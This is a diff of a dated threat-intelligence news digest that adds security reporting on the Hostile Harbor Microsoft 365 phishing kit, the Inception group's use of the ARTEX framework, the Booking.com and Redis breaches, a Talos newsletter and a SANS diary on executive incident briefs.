@@ -1,8 +1,392 @@
-# CI Overwatch digest: 2026-12-18 02:57 PHT
-463 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
+# CI Overwatch digest: 2026-12-18 09:27 PHT
+465 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
 Evidence flags show where each record came from and how complete it is, not whether the claims are true. first-party = the vendor's or an official body's own feed; press = independent outlet; aggregator = a Google News search result; N sources = distinct feeds covering the story; text = full text saved, excerpt only, or no text saved.
 
-## Attacks, Breaches & Threat Intel (463)
+## Attacks, Breaches & Threat Intel (465)
+### [Proactive Leadership Communication as Part of Incident Management, (Fri, Dec 18th)](https://isc.sans.edu/diary/rss/33636)
+2026-12-18 · SANS ISC
+Evidence: press · single source · full text
+
+> The SANS FOR578 (Cyber Threat Intelligence) curriculum emphasizes a foundational truth: data and information are not intelligence until they are analyzed and delivered to answer...
+
+If you have spent any time on the front lines of incident response or security operations, you already know how this routine plays out. A major vulnerability hits the news, and before you can get your morning coffee, your inbox and/or chat channels (or worse yet, your manager's) are flooded with variations of the same message from senior leadership: "Saw this in the news: are we vulnerable? What are we doing about it?"
+
+The sheer volume of recent vulnerabilities uncovered by improved AI-assisted scanning, combined with AI-enabled attack tools that, as the UK National Cyber Security Centre (NCSC) noted in its 2026 Annual Review, substantially increase the scale and speed of familiar attack techniques, has already put security teams at serious risk of responder burnout. When adversaries operate at that tempo, anything that can be done to reduce unnecessary strain on responders must be considered. Every hour your team spends answering ad-hoc executive inquiries is an hour stolen from incident coordination and response. Establishing a communication channel in advance can go a long way to reducing the impact of these queries.
+
+Why Executive Inquiries Happen Senior executives ask questions because they are accountable for organizational business risk, not because they want to disrupt the security team. When leadership reads about a critical flaw or a looming browser certificate deprecation in the press and has heard nothing from their own defenders, that silence creates a vacuum. In intelligence analysis, we warn against the argument from silence fallacy: drawing a conclusion simply because no evidence or information has been presented. Yet in a corporate boardroom, silence from cybersecurity almost always gets interpreted as either a lack of awareness or an active crisis.
+
+Without an established, proactive communication rhythm, every major headline triggers a predictable resource drain:
+
+Context-switching: Senior engineers and incident responders get pulled out of an active incident, or proactive work that reduces risk, to translate technical advisories into business language.
+
+Duplicated effort: Multiple executives ask slightly different versions of the same question, forcing the team to write one-off status updates repeatedly.
+
+Reactive prioritization: Teams get caught up in chasing whichever story made the loudest headline rather than focusing on reducing the organization's risk profile.
+
+Anticipating What Leaders Need to Know The most effective way to eliminate those interruptions is to stop waiting for the questions to arrive. In Cyber Threat Intelligence (CTI), good support means understanding stakeholder needs and anticipating what decision-makers will ask before they have to pick up the phone.
+
+When a major vulnerability or encryption change hits mainstream business news, you already know what the C-suite and board are wondering: Does this affect our operations? Are customer services at risk? Do we have a plan? By anticipating those questions and pushing a short, proactive brief out the door early, you replace reactive firefighting with calm, predictable governance.
+
+A trap many technical practitioners fall into is assuming that because executives don't understand the nuances of cybersecurity, they "just don't get it," or worse, treating them as unintelligent. That mindset is both wrong and counterproductive. Leadership is not stupid. Executives are simply smart about other things (such as capital allocation, operational continuity, regulatory exposure, customer trust, and market strategy), which are the exact capabilities that make them effective leaders. When a CFO or VP of Operations asks whether an elliptic curve announcement will take down customer-facing applications, they are doing their job and want to understand how their job is impacted.
+
+Because your audience is largely non-technical, effective executive communication has to be tailored specifically to how leaders consume information and make decisions. Writing in plain, simple language isn't "dumbing things down." It is stripping away unnecessary technical jargon so intelligent decision-makers can immediately grasp business impact, timeline, and risk without needing a glossary.
+
+Applying Core CTI Principles You do not need a large, formal CTI department to break the reactive fire-drill cycle. The SANS FOR578 (Cyber Threat Intelligence) curriculum emphasizes a foundational truth: data and information are not intelligence until they are analyzed and delivered to answer a specific decision-maker's need. Even if your "intelligence function" is just one senior analyst or incident lead wearing multiple hats, four core principles from the FOR578 framework can immediately protect your responders' time:
+
+Start with Priority Intelligence Requirements (PIRs): In CTI, the Intelligence Life Cycle begins with Planning and Direction, which means defining Priority Intelligence Requirements (PIRs) before an incident occurs. A PIR is simply a straightforward, agreed-upon business question that drives what your team monitors and reports on (for example, "Are our public-facing web applications or website security certificates affected by critical vulnerabilities or imminent browser trust changes?"). Agreeing on PIRs in advance helps you anticipate leadership concerns and filter out noise so you only brief executives on what actually matters to the business.
+
+Tailor Intelligence to the Strategic Audience: FOR578 distinguishes between Tactical intelligence (technical indicators like IPs and file hashes for SOC analysts), Operational intelligence (attacker behaviors and campaigns for incident responders), and Strategic intelligence (big-picture business risk, timelines, and resource decisions for executives and the CISO). Sending a raw vulnerability scan or cryptographic breakdown to an executive creates confusion; giving them plain-language strategic context enables decisions.
+
+Separate Facts from Assessments: Good intelligence writing clearly separates observables (verified facts, such as the results of a software or certificate inventory check) from interpretations (your analytical judgment of what those facts mean for the business). Keeping what you have verified distinct from what you conclude prevents confusion and builds credibility with leadership.
+
+Lead with Bottom Line Up Front (BLUF): Executives rarely have time to read a multi-page narrative between meetings. Leading with a BLUF (two or three plain sentences stating what happened, whether the organization is affected, and what is being done) delivers immediate clarity.
+
+Using AI to Accelerate Brief Creation One common objection to proactive reporting is simple bandwidth: "We're already stretched thin. Who has time to research, translate, and format executive briefs?"
+
+AI technology can also substantially reduce the effort required to generate these briefs. Used properly, generative AI is an exceptional assistant for researching and summarizing vendor advisories, drafting plain-language explanations for complex concepts, and formatting raw technical notes into a clean BLUF structure. What used to take a senior responder 60 to 90 minutes of staring at a page can often be drafted and formatted in ten.
+
+However, using AI does not absolve you of responsibility for the final product. An AI model does not know your specific technical environment, the services your organization provides, or your company's business priorities. It cannot see which legacy portal supports a critical revenue stream or which public-facing systems were already migrated last quarter. Left unchecked, it can also hallucinate version numbers or misstate timelines.
+
+In intelligence tradecraft, we validate every indicator and guard against analytical biases, and the exact same discipline applies to AI-assisted drafting. Before a single word goes to leadership, a human practitioner must verify that every technical claim is accurate, ground the impact assessment in your actual internal environment and services, and frame the message around your organization's real business priorities. Let AI handle the heavy lifting of phrasing and formatting, while you own the truth, context, and relevance of the assessment.
+
+Four Questions Every Proactive Executive Brief Should Answer Whenever a major vulnerability or industry shift hits the news, sending a short, plain-language proactive note that answers four simple questions will preempt the vast majority of inbound interruptions:
+
+What happened? A two-sentence, jargon-free explanation of the issue and why it is in the news.
+
+Does it affect us? A clear Yes, No, or Under Investigation based on our actual environment and services. (A proactive "We saw this news, we checked our systems, and we are not affected" is one of the highest-trust messages security can send.)
+
+What have we done, or what is underway? Concrete actions already completed or scheduled, written in plain English with target completion dates.
+
+What do we need from leadership? Either "No executive action required; next update on [Date/Time]" or a specific business approval or budget decision.
+
+Sample Executive Brief Below is a practical template modeled on recent elliptic curve (P-256) encryption headlines. Notice how it avoids jargon, is easy to read, and gives a busy CEO or CFO the business facts in under 30 seconds. This brief was created by Google Gemini using a template and input provided by me. I did no editing except for some basic formatting for readability.
+
+SECURITY BRIEF
+
+SUBJECT: Upcoming Web Browser Security Changes (Feb-Mar 2027) - No Disruption Expected
+
+SUMMARY
+
+Not an attack / No immediate impact: Recent news about government encryption warnings and web browser changes is not a cyberattack or active outage, and has no immediate impact on our operations.
+
+Core business is safe: Based on our certificate inventory, all of our main customer-facing websites are unaffected.
+
+Minor routine updates: Only three secondary portals need standard security updates before February 23, 2027, and that work is already scheduled with minimal expected downtime.
+
+WHAT HAPPENED Every secure website uses a digital security certificate (similar to a verified digital ID card) to prove the site is legitimate and protect visitor data. Following recent U.S. government guidance on modernizing encryption, Microsoft, Google, and Apple announced they will stop trusting website certificates tied to an older issuing standard starting February 23, 2027 on Windows and March 15, 2027 in Chrome, Edge, and Safari browsers. After those dates, visitors to any site still using those older certificate chains will see a browser warning screen.
+
+POTENTIAL IMPACT • Main Customer & Corporate Websites: No impact. All 42 of our primary websites already use newer-standard security certificates that remain fully trusted. • Secondary / Vendor-Hosted Portals: Low impact. Three older support portals use the retiring certificate style and will be updated well ahead of the deadline. • Internal Company Systems: No impact from the browser deadlines; these systems are already included in our normal multi-year technology refresh plan.
+
+WHAT WE HAVE DONE & NEXT STEPS
+
+Audit Complete (Dec 10): Checked every public-facing company website to confirm which security certificates each site uses.
+
+Updates Scheduled (Target: Jan 15, 2027): Working with our website vendors to replace the three older certificates, which puts us more than five weeks ahead of the first browser deadline.
+
+Long-Term Readiness: Incorporating next-generation ("post-quantum") encryption support into our planned Q2 2027 network upgrades.
+
+ACTION REQUIRED FROM LEADERSHIP • None. No budget or executive approvals are needed. We will send a short confirmation once the three portal updates are verified in January.
+
+Making Proactive Reporting a Habit The first time you send a proactive, plain-language brief like this, a few executives may still reply to thank you or ask a clarifying question. By the third or fourth cycle, whether it involves an emergency software patch or an industry encryption change, leadership learns two things: your team anticipates their concerns ahead of the news cycle, and if an external event poses a real risk to the business, you will explain it clearly and come with a plan.
+
+In a threat landscape where AI enables attackers to probe and exploit weaknesses faster than ever, using AI responsibly to speed up your own plain-language executive reporting, while applying your own knowledge of your environment, services, and business priorities, buys back uninterrupted hours for your responders when they need them most.
+
+References SANS Institute - FOR578: Cyber Threat Intelligence Curriculum & GIAC GCTI Course Overview UK National Cyber Security Centre (NCSC) - Annual Review 2026 National Security Agency (NSA) - NSA Advises Immediate Transition to Post-Quantum Cryptography to Protect National Security Systems (Dec. 2, 2026) DigiCert - Browsers Move to Accelerate the Post-Quantum Certificate Transition (ECDSA P-256 CA Distrust Timelines)
+
+** The words are mostly mine. Research, and editing assistance were provided by Google Gemini **
+
+(c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License.
+
+### [Abbott Suffers 14M+ Data Breach & Class 1 Device Recall](https://www.darkreading.com/cyberattacks-data-breaches/abbott-14m-data-breach-class-1-device-recall)
+2026-12-17 · Dark Reading
+Evidence: press · single source · no text
+
+### [Inception joins the ARTEX hacking party](https://www.theregister.com/cyber-crime/2026/12/17/inception-joins-the-artex-hacking-party/5317534)
+2026-12-17 · The Register Security
+Evidence: press · single source · full text
+
+> ” The latter would look like an initial access broker partnership, where one group or individual finds and exploits vulnerabilities to break into corporate networks, and then...
+
+Data theft and extortion crew Inception used the agentic AI framework ARTEX in its recent attacks, according to Palo Alto Networks Unit 42 researchers. Inception is a new cybercrime group that some security researchers theorize is a rebrand of ShinyHunters, or at least includes some ex-members of that gang who haven’t been arrested. Like ShinyHunters, Inception typically uses social engineering and specifically voice-phishing to gain access to its victims’ environments. Unit 42 calls Inception a “Com-affiliated extortion brand.” The Com (short for "community") is a loosely knit network of online groups whose young members participate in a range of illicit activities including hacking, swatting, digital extortion, real-life shootings, and other physical violence. Many security researchers consider ShinyHunters to be connected to The Com. On Tuesday, the threat intelligence and incident response team said they spotted Inception using ARTEX “in a campaign targeting organizations operating across numerous industries.” This, according to researchers Reese Lewis and Matt Brady, “represents a change in the standard playbook and introduces the possibility that defenders who see ARTEX in their environment could be dealing with a Com-affiliated extortion actor.” In an interview with The Register, Brady said Unit 42 made the connection based on stolen data posted to Inception’s data leak site and also shared with the victim organization, with artifacts including user-agent strings matching ARTEX use. “In at least one investigation, we were able to confirm that ARTEX was used to obtain data that was ultimately leveraged by Inception to extort at least one victim,” Brady said, adding that Unit 42 believes the campaign extended well beyond the one victim and likely hit organizations across the healthcare, manufacturing, technology, and retail industries. The investigation remains ongoing, and at this point, the threat hunters don’t know whether the digital intruders accessed the victim’s environment via a fake IT help-desk call – as they typically do – or used the agentic framework to find and exploit vulnerabilities in the systems. “At this point, there's two logical possibilities,” Brady said. “Either the attackers associated with Inception are now leveraging agentic offensive frameworks like ARTEX to establish initial access and automate more of their attacker lifecycle than they ever have before, or they're partnering with other operators of ARTEX - I'm not aware of that occurring before.” The latter would look like an initial access broker partnership, where one group or individual finds and exploits vulnerabilities to break into corporate networks, and then sells that access to other criminals to use in their ransomware or data-theft attacks. “If the Inception attackers are using an AOF like ARTEX, it's a massive deviation in their playbook that we've observed for several years now, and it's one more initial access vector that organizations are going to have to guard against,” Brady said. AOF stands for agentic offensive framework, and these AI tools like ARTEX and Cairn have become massively popular with all types of miscreants – from government-backed cyberspies to script kiddies – looking to carry out autonomous intrusions as witnessed by the recent NemesIIS attacks. “There’s a lot of unskilled threat actors causing a lot of unnecessary noise using these AOFs, and they don't even know how to monetize it,” Brady said. “But for the skilled ones, it is enabling them to move at both speed and scale that we've never seen before, and that's a concerning thing. It's really a force multiplier for the ones that actually know what the heck they're doing.” ®
+
+### [Hostile Harbor: The Phishing Kit That Takes Over Microsoft 365 Accounts in 18 Seconds](https://blog.checkpoint.com/email-security/hostile-harbor-the-phishing-kit-that-takes-over-microsoft-365-accounts-in-18-seconds/)
+2026-12-17 · Check Point Blog · Check Point
+Evidence: first-party · single source · full text
+
+> In as little as 18 seconds after its first sign-in, it registers an authenticator the attacker controls
+
+A familiar email, a link that starts on a trusted domain, and an automated account takeover that survives a password reset.
+
+Phishing emails are getting harder to spot because the links in them increasingly look, and start out, legitimate. Hostile Harbor, a phishing kit documented in mid-December, is a clear example. It is an adversary-in-the-middle (AitM) kit that relays real Microsoft 365 sign-ins, captures the session, and then scripts the takeover. In as little as 18 seconds after its first sign-in, it registers an authenticator the attacker controls. Published reports tie the kit to more than 2,890 successful logins across 286 identities at 265 organizations. Those figures count sign-in events, not individual victims.
+
+In this post we explain how the attack works, how Check Point detected and blocked it for our customers, and how to protect your organization.
+
+Anatomy of the attack
+
+A familiar-looking email arrives. The lure may refer to employee handbook updates, e-signature requests, invoices, or a shared document. Reports suggest many messages come from compromised business contacts. The links often start on trusted services such as SendGrid, Google Apps Script, Smartsheet, or OneDrive.
+
+The link appears legitimate. In one variant, the link points to a genuine login.microsoft.com URL. The attacker builds these URLs by registering applications in their own Microsoft tenants beforehand. Reports link 11 such lure applications to the campaign, each used for up to about two weeks.
+
+The link redirects to a phishing page. The page impersonates the Microsoft sign-in and tries to steal the victim’s credentials. It sits behind Cloudflare Turnstile and anti-analysis checks that filter out researchers and scanners. The kit relays the password through a residential proxy near the victim, so location-based Conditional Access checks see nothing unusual. If the victim approves the real MFA prompt, the kit receives the session token.
+
+The takeover is automated. The kit then uses Microsoft’s My Sign-Ins service to register a software authenticator, often named NO_DEVICE, which gives the attacker a way back in after a password reset. The full takeover sequence appeared in 206 of 256 incidents examined closely in published analysis. The fastest follow-on sign-in came 18 seconds after the kit’s first sign-in, and the median was 3.5 minutes.
+
+One point of context: Microsoft has documented this kind of OAuth redirection as abuse of intended behavior, not a software flaw, and the redirect itself does not hand the attacker a token.
+
+Check Point detection and blocking
+
+Because these emails can look legitimate until the link redirects to a credential-harvesting page, inspecting the link itself is the best way to find them. Our detection looks for links to Microsoft’s sign-in service that use an OAuth authorization request set to skip the login prompt and carry a long-encoded value, which can include the recipient’s email address so the phishing page can prefill it. Attackers may also pad the link path to evade simple string matching. In the last 14 days, Check Point detected 13,395 cases of phishing emails containing these links, affecting over 2,000 customers, and blocked them before they reached users. As with any link-based detection, not every match is necessarily part of this specific campaign, and the pattern may not catch every email in it, so we continue to look at the surrounding signals.
+
+How to protect your organization
+
+Deploy prevention-first email security. Choose a tool that inspects every message before it reaches the inbox, rather than removing threats after delivery, so users never get the chance to click. Check Point Email & Collaboration Security blocks phishing before it reaches your users.
+
+Inspect links, including those on trusted domains. Use email security that checks where a link actually leads, not just the sender or the domain it starts on. A link on a genuine Microsoft domain can still end at a phishing page.
+
+Require phishing-resistant MFA. FIDO2 security keys, passkeys, or Windows Hello for Business stop the relay, because the credential is bound to the legitimate domain.
+
+Protect authentication-method registration. Use Conditional Access to protect the “Register security information” action and require a compliant device for Microsoft 365 access where practical.
+
+Respond fast if an account is compromised. Revoke sessions and refresh tokens, remove unauthorized authentication methods, and reset the password. Resetting the password alone is not enough, because the attacker may have registered their own authenticator. Warn contacts if the mailbox sent phishing emails.
+
+Key takeaway
+
+Hostile Harbor shows how scripted attacks can move faster than most response processes. Stopping the email before it is clicked, backed by identity-side monitoring and phishing-resistant MFA, closes the gap.
+
+Sources
+
+Cyber Security News: Hostile Harbor Phishing Kit Takes Over Microsoft 365 Accounts in as Little as 18 Seconds
+
+BleepingComputer: Phishing kit hijacks 2,800 Microsoft 365 accounts in automated attacks
+
+Daily Security Review: Hostile Harbor Kit Hijacks Microsoft 365 Accounts by Relaying MFA
+
+### [2027: WWT Moves to Turn Kogi East’s 1,137 Polling Units for Tinubu, Unveils ‘Mouth-to-Mouth’ Campaign](https://news.google.com/rss/articles/CBMivAFBVV95cUxQM2hNUnAxbmlYM29DM2lrTTBlekQ1enkzVTRSMzVFX19VUFR3TVBIUXBMV0lxYm5iWnJfaUtjel9ndUgxX3FGQzM4YWFHNTlyMk9ZdUtnTG1uV1d4cWdfQ1hoS3M1REtwbmZ2eU9TWTN3VVhObktUeWgyc0dkWjZwMXNtUUZtNzZ0WC1rM29KeUNWcGkxM2hCMnV0VGZPV3NZbXNiaWV3eElpV1ZFVUMtREpBVVRQZVBqd29JTw?oc=5)
+2026-12-17 · Google News: WWT · WWT
+Evidence: aggregator · aggregator only · no text
+
+### [An American Accused of Hacking Motorola Vanished in a Plane. We Found It—and Him](https://www.wired.com/story/an-american-accused-of-hacking-motorola-vanished-in-a-plane-we-found-it-and-him/)
+2026-12-17 · Wired Security
+Evidence: press · single source · full text
+
+> The plea agreement says he duped his ex-colleagues into entering their login credentials into a fake website, and then, according to the indictment, allegedly used their...
+
+Motorola did not immediately respond to a request for comment.
+
+According to the indictment, Mahn ran a months-long effort to access the systems of his former employer. The plea agreement says he duped his ex-colleagues into entering their login credentials into a fake website, and then, according to the indictment, allegedly used their information to access features for which he would have had to pay around $200. With that license, prosecutors claim, Mahn was able to unlock features on the company’s commercial radios. While inside the company’s systems, Mahn also exfiltrated software “source code,” the indictment reads. It’s not clear what, exactly, Mahn was allegedly after.
+
+As he was facing those criminal charges, Mahn applied for a passport under a fake name, with forged supporting documents, the indictment claims. He wrote to his US representative’s office: “I have just found out I need to book international travel shortly for family reasons in the coming weeks to Germany.”
+
+Mahn pleaded guilty to one count of wire fraud and one count of passport fraud in 2023. He was still on supervised release when he disappeared.
+
+Mahn was summoned again by a federal grand jury on December 1, according to a copy of the summons provided to WIRED by Dougan. The letter says Mahn is the target of a grand jury investigation for computer fraud and aggravated identity theft.
+
+The US Attorney’s Office for the New Hampshire district declined WIRED’s request to comment.
+
+Dougan says the possible new charges could be brought against Mahn because he “got caught up in my hacked archive.”
+
+In November, Dougan’s laptop was hacked by a pro-Ukrainian cyberactivist group calling itself BORSCHT. The contents of his computer were uploaded to the web, where journalists and researchers combed through thousands of files and messages. They revealed that Dougan had extensive contact with Russian intelligence services, and confirmed his role in running an expansive disinformation network—funded, in part, by Russian oligarch Yevgeny Prigozhin. Prigozhin’s plane was downed as he was flying from Moscow to St. Petersburg in 2023, but his disinformation campaign lives on.
+
+Dougan’s flight from justice followed a similar path: As he writes in his book, Dougan took a small plane into Canada, where he boarded a flight to Europe and crossed into Russia. Since arriving in Moscow, Dougan claims to be in possession of material implicating Democratic politicians in wrongdoing and ties to sex trafficker Jeffrey Epstein—though he has never provided proof for those claims, and there is reason to be skeptical.
+
+But Dougan says Mahn came to Russia with exfiltrated information as well. “He brought with him a lot of information on the surveillance state in America,” Dougan wrote, including Motorola-made surveillance equipment used abroad.
+
+Dougan says Mahn would have more to say in the days to come.
+
+### [Booking.com warns of third-party breach exposing ID verification data](https://www.bleepingcomputer.com/news/security/bookingcom-warns-of-third-party-breach-exposing-id-verification-data/)
+2026-12-17 · Bleeping Computer
+Evidence: press · single source · full text
+
+> Yesterday, online travel booking platform Hostelworld also disclosed a data breach after attackers exploited a vulnerability in its systems to access guests' contact details and...
+
+Booking.com is warning about a data breach at a third-party identity verification service provider that exposed potentially sensitive personal information, including identification document data.
+
+In data breach notifications seen by BleepingComputer, the online travel booking platform says unauthorized third parties may have accessed personal information previously submitted as part of the company's identity verification process.
+
+The compromised data includes personal information from identification documents, images submitted during identity verification, and the results of those verifications.
+
+Booking.com has not disclosed the name of the affected service provider or the specific types of identification documents and personal information exposed in the breach.
+
+The company stresses that its own systems were not compromised in the incident.
+
+"We would like to assure you that Booking.com’s own systems were not affected by this incident; our systems and platforms remain safe and secure," reads the data breach notification.
+
+The notification says the third-party provider has investigated, remediated, and contained the breach and implemented additional security measures to protect its systems.
+
+Booking.com says it is now monitoring the investigation and the provider's response to reduce the risk of future security incidents.
+
+The company is warning affected individuals to watch for potential phishing and fraud attempts, particularly unsolicited emails, phone calls, and text messages requesting personal information or bank transfers.
+
+Booking.com also recommends that recipients use unique passwords for their online accounts and regularly review their bank and credit card statements, emails, rewards accounts, and tax documents for suspicious activity.
+
+It is currently unclear when the breach occurred, how many individuals were affected, and whether the incident impacts travelers, accommodation partners, or both.
+
+Yesterday, online travel booking platform Hostelworld also disclosed a data breach after attackers exploited a vulnerability in its systems to access guests' contact details and booking information. Customers later reported phishing attempts over WhatsApp using their private reservation details.
+
+BleepingComputer has emailed Booking.com with questions about the breach, including the name of the affected service provider and the number of impacted individuals, and will update this article when we receive a response.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+German drugstore dm discloses Bazaarvoice customer data breach
+
+US Justice Department confirms cyberattack amid AI hacking wave
+
+Luxury watchmaker OMEGA discloses data breach impacting customers
+
+Hostelworld data breach exposes guest bookings, contact details
+
+Hackers breach Redsys payment gateway, 500,000 credit cards exposed
+
+### [Redis suffers security breach exposing customer database backups](https://www.bleepingcomputer.com/news/security/redis-suffers-security-breach-exposing-customer-database-backups/)
+2026-12-17 · Bleeping Computer
+Evidence: press · 2 sources · full text
+
+> The researchers also found evidence that four workflow runs had been deleted, likely to reduce the trace left by the attack
+
+Redis has disclosed a security incident in which attackers gained unauthorized access to its development and software release infrastructure.
+
+As a result, credentials were exposed, and customer database backups were stolen.
+
+The initial compromise occurred on December 13. On the following day, a threat actor compromised GitHub tokens to add malicious workflows to public and internal Redis repositories.
+
+“The workflows ran in internal repositories and exposed a limited number of credentials,” Redis explained.
+
+“We also confirmed that the attacker retrieved 8.4 MB of backup data from a small set of 26 entry-level Redis databases purchased through third-party services in Redis-managed storage.”
+
+Redis identified malicious workflow files in nine public repositories, including projects associated with Redis Search, RedisJSON, and Redis Time Series.
+
+However, the Redis team noted that it has found no signs of tampering with distributed software packages or container images yet.
+
+The project also noted that none of the official Redis client libraries were affected.
+
+Redis is one of the world's most used in-memory data stores, commonly deployed as a database, cache, message broker, and streaming engine.
+
+It is commonly used for caching, real-time applications, task queuing, and session management, offering RAM-based storage that allows for fast read and write operations.
+
+The exposure of 26 customer database backups is relatively limited, considering the number of Redis deployments; however, the compromise of development infrastructure, build systems, and release credentials raises broader software supply chain security concerns.
+
+APT signing key compromised
+
+A StepSecurity report describes an attack involving two compromised engineering accounts: one used to push 27 commits across nine repositories within 15 minutes, and the other interacting with the Redis Cloud Terraform provider repository.
+
+Two malicious workflows targeted a build environment with access to the private signing key used for Redis's APT repository.
+
+This is the key that verifies the package’s authenticity on the APT package manager, commonly used in Debian and Ubuntu-based Linux distributions.
+
+Redis has replaced its package signing key and is instructing users who install or update the software through its official APT and RPM repositories to remove the old trusted key and configure the replacement.
+
+StepSecurity says it has seen no evidence that the attacker attempted to abuse the stolen key as of the time of their report.
+
+The researchers also found evidence that four workflow runs had been deleted, likely to reduce the trace left by the attack.
+
+StepSecurity has also found possible connections to a similar attack against Beancount.io, although it lacks sufficient evidence to attribute both incidents to the same attacker.
+
+Those who installed or updated Redis software on or after December 14 should follow Redis's incident guidance and contact support if they have concerns.
+
+The date was given as a precautionary cutoff, as Redis has found no evidence of package or container image tampering so far.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+HashiCorp GitHub breach exposes keys used to publish software
+
+mSecure password manager hack prompts password reset warnings
+
+24-year-old Oracle24Shell database flaw lets remote hackers run commands
+
+AI-powered attack hijacked DEUTZ SerDia updates to push infostealer
+
+Woolworths reports $180 million sales loss after cyberattacks
+
+### [Pour one out for our incident response friends](https://blog.talosintelligence.com/pour-one-out-for-our-incident-response-friends/)
+2026-12-17 · Talos Intelligence · Cisco Security
+Evidence: first-party · single source · full text
+
+> (Bleeping Computer) CISA: Ransomware gangs now exploiting VMware auth bypass flaw Tracked as CVE-2023-20867, this flaw was found in the vgauth module and can be exploited only...
+
+Whooooweeeee! What a heck of a past 60 days. NemesIIS, am I right? Or was it PHP2Shell? Terminal2Shell? IIS2Bleed? I can’t keep them straight anymore, even the joke websites, and odds are most you can’t either. This is our new normal. The Known Exploited Vulnerability (KEV) database, published by CISA, tracks CVEs that have been weaponized and are doing damage. As of writing this, CISA's KEV catalog has reached 1,826 entries, and 342 of them were added in 2026. That's up roughly 40% (!!!) from 2025's 245 and it’s the biggest year since the catalog's 2022 launch backfill. And the year isn’t even over yet. My bet is we hit 360.
+
+The tempo and severity of our new world has forced me to conclude that there are two classes of consumers as it comes to patching and change management in IT: The Quick and the Dead. The game has changed, and businesses that don’t want to see themselves on a ransomware cartel site are going to be forced to adapt or see agentic offensive framework (AOF)-assisted spray-and-pray attacks ruin them.
+
+Business-critical systems that can’t go offline without cogent recovery and failover are real issues, and no one wants to eat the risk if a patch fails or causes instability. I get it. Consider the alternative: Your 30 day critical patching window is now short by about 29 days, 23 hours. In many ways this was always the case. We knew that patches are reversed, and the vulnerability is discovered and weaponized super fast. What’s changed is the speed and scale, and that’s all thanks to AI and the advent and adoption of AOFs. The amount of damage you can do at scale and in parallel is the new frontier for adversaries. Sucks, doesn’t it?
+
+If you want to hold your finger up in the air and test the winds of change, go look at the current market for retainers in incident response. They are booked up in a way never seen before across every shop and vendor. Many are not accepting new customers! The absolute volume here is stupendous and unprecedented, and I hate to say it, but this is our new normal.
+
+Speaking of new normal — let’s take a moment to give a shout out to our DFIR responders out there. Look after your mental health and look after each other. This is peak burnout territory, so make sure you’re working with your teams and leadership to rotate your work exposure and dosage. The superlative human Matt Linton, who runs DFIR for Mandiant/Google, published an outstanding survey measuring burnout. Matt is a volunteer firefighter, incident responder, and a very experienced IR professional. He understands trauma, burnout, and the high cost of this work to people. Read the blog post. We, as an industry, are running really hot for burnout, and he has the data to prove it.
+
+When this crisis is over, and it eventually must be, there will others hurt by this. Not just the victims, but the helpers. We must look after each other. It’s the only way we all make it.
+
+This is our last newsletter of 2026, so we’ll see you in the new year, friends!
+
+The one big thing
+
+Talos' latest podcast episode highlights the rapid escalation of agentic offensive frameworks (AOFs) like ARTEX and CyberStrikeAI. In recent Talos Incident Response engagements, guests Yuri Kramarz and Craig Jackson have seen these tools operate around the clock to scan networks, identify vulnerabilities, and harvest credentials at unprecedented speeds. By automating the discovery of basic security gaps, these frameworks allow threat actors to establish footholds and move laterally before human defenders even realize what hit them.
+
+Why do I care?
+
+These tools actively hunt for systems lacking endpoint detection and response (EDR) coverage, deliberately establishing footholds in your network's blind spots to evade detection. Furthermore, they completely upend traditional behavioral detection methodologies. Unlike human adversaries who rely on predictable habits and playbooks, AOFs exhibit erratic and illogical behaviors, like executing the same command a dozen times in a single second.
+
+So now what?
+
+Defenders need to get back to basics and make attackers waste their compute tokens on robust cyber hygiene. Start by drastically reducing your attack surface by auditing exposed IP spaces, shutting down forgotten legacy applications, and locking down credential management, including SSH keys. Ensure your EDR deployment is as close to 100 percent as possible and harden those connectors so AI tools cannot easily disable them. Finally, update your tabletop exercises to account for the human toll of fighting a 24/7 automated adversary and start integrating AI into your own defensive workflows.
+
+Listen to the Talos Takes episode for more intel from the defenders who are facing AOF incidents every day.
+
+Top security headlines of the week
+
+Multiple ransomware groups hit Microsoft NemesIIS vulnerability Microsoft shared threat intelligence about active exploitation of the vulnerability Friday. Ransomware groups quickly entered the fray and are targeting vulnerable servers at scale. (Cybersecurity Dive)
+
+AI-powered attack hijacked DEUTZ SerDia updates to push infostealer Hundreds of organizations have been affected by a supply-chain attack that compromised the update infrastructure for SerDia, software used to diagnose DEUTZ engines, and delivered information-stealing malware. (Bleeping Computer)
+
+CISA: Ransomware gangs now exploiting VMware auth bypass flaw Tracked as CVE-2023-20867, this flaw was found in the vgauth module and can be exploited only by attackers with ESXi root access. (Bleeping Computer)
+
+Akira ransomware disrupted, bulletproof hosting provider arrested On December 9, a 25-year-old Ukrainian national suspected of providing bulletproof hosting services to Akira and to other cybercrime groups was arrested in Romania, under an arrest warrant issued by Swiss authorities. (SecurityWeek)
+
+Researchers found that video games like Tetris can hinder AI cyber attacks Researchers at security company Tracebit identified an unusual tool that could help combat the growing threat of AI-powered cyberattacks: old-school video games like Tetris, Space Invaders, and Frogger. (TechCrunch)
+
+Can’t get enough Talos?
+
+Bridging PR and cyber research with Blake Thompson Heuer What does it take to manage public relations for one of the world's most trusted threat intelligence teams? Blake shares his journey from journalism to the heart of the security industry, the challenges of translating technical info for media, and why trust is the most important currency in the digital age.
+
+Microsoft releases update to address CVE-2026-105519 Cisco Talos is tracking the out-of-band (OOB) disclosure of CVE-2026-105519, affecting Microsoft IIS.
+
+CVE-2026-142748 (NemesIIS) and CVE-2026-145705 (IIS2Bleed) Talos is tracking two of the vulnerabilities that were disclosed and patched by Microsoft on December 8th 2026.
+
+Upcoming events where you can find Talos
+
+JSAC2027 (Jan. 19 – 22) Tokyo, Japan
+
+Insomni’hack (Feb. 1 – 5) Lausanne, Switzerland
+
+Cisco Live London (Feb. 8 – 12) London, U.K.
+
